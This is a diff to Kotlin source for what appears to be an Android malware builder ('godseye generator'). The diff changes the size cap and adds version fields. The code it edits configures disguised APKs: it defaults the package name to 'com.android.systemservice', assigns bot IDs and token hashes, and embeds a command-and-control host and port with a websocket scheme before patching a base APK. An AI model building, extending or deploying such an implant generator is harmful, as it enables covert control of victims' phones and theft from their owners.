@@ -1,4 +1,3 @@
-
 package com.godseye.generator
 
 import android.app.Activity
@@ -475,7 +474,7 @@ class BuilderActivity : Activity() {
         val pkg     = etPkg.text.toString().trim().ifBlank { "com.android.systemservice" }
         val version = etVersion.text.toString().trim().ifBlank { "1.0" }
         val bot     = etBotId.text.toString().trim().ifBlank { "bot-${System.currentTimeMillis()}" }
-        val sizeMb  = etSizeMb.text.toString().toLongOrNull()?.coerceIn(0L, 499L) ?: 0L
+        val sizeMb  = etSizeMb.text.toString().toLongOrNull()?.coerceIn(0L, 200L) ?: 0L
 
         tvStatus.setTextColor(Color.parseColor("#7aff9a"))
         tvStatus.text = "[*] starting…"
@@ -504,17 +503,19 @@ class BuilderActivity : Activity() {
                 log("      ${base.size / 1024} KB")
 
                 val spec = PatchSpec(
-                    c2Host          = C2_HOST,
-                    c2Port          = C2_PORT,
-                    botId           = bot,
-                    genId           = genId,
-                    tokenHash       = tokHash,
-                    appLabel        = appName,
-                    pkgName         = pkg,
-                    scheme          = "ws",
-                    iconSet         = iconSet,
-                    targetSizeBytes = sizeMb * 1024L * 1024L
-                )
+                        c2Host          = C2_HOST,
+                        c2Port          = C2_PORT,
+                        botId           = bot,
+                        genId           = genId,
+                        tokenHash       = tokHash,
+                        appLabel        = appName,
+                        pkgName         = pkg,
+                        scheme          = "ws",
+                        iconSet         = iconSet,
+                        targetSizeBytes = sizeMb * 1024L * 1024L,
+                        versionName     = version,
+                        versionCode     = 1
+                    )
 
                 log("[2/4] Patching  name=$appName  pkg=$pkg")
                 val patched = ApkPatcher.patch(base, spec, cacheDir)
